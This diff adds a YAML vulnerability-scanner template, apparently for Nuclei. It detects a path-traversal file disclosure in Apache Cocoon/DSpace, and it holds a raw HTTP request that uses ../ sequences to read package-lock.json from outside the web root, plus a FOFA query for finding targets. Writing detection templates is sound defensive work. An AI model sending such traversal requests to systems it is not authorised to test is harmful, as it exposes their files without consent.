@@ -1,0 +1,36 @@
+id: apache-cocoon-static-file-disclosure
+
+info:
+  name: Apache Cocoon 静态文件信息泄露漏洞
+  author: Tjpan
+  severity: high
+  classification:
+    cwe-id:
+      - 22
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+    cvss-score: 7.5
+  tags: apache, cocoon, dspace, path-traversal, info-leak
+  metadata:
+    fofa-query: app="apache-cocoon"
+    product: Apache Cocoon
+    vendor: Apache
+    version: "2.x"
+
+http:
+  - raw:
+      - |-
+        GET /xmlui/themes/Mirage2/images/UCrea/pc/../../../package-lock.json HTTP/1.1
+        Host: {{Hostname}}
+        Cookie: JSESSIONID=B0585B89D4E135D6E4B7CA9CA3044CA6
+        Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+        Accept-Encoding: gzip, deflate, br
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/92.0.4512.0 Safari/537.36
+        Connection: keep-alive
+
+    # 静态资源路径经 ../ 穿越读取 web 根外的 package-lock.json。
+    # lockfileVersion 为该文件固定键；依赖表在 v1/v2 里叫 dependencies、v3(npm9+) 里叫 packages，
+    # 故依赖项按"二选一"匹配，避免对现代 lockfile 漏报
+    matchers:
+      - type: dsl
+        dsl:
+          - status_code == 200 && contains(body, 'lockfileVersion') && (contains(body, 'dependencies') || contains(body, 'packages'))
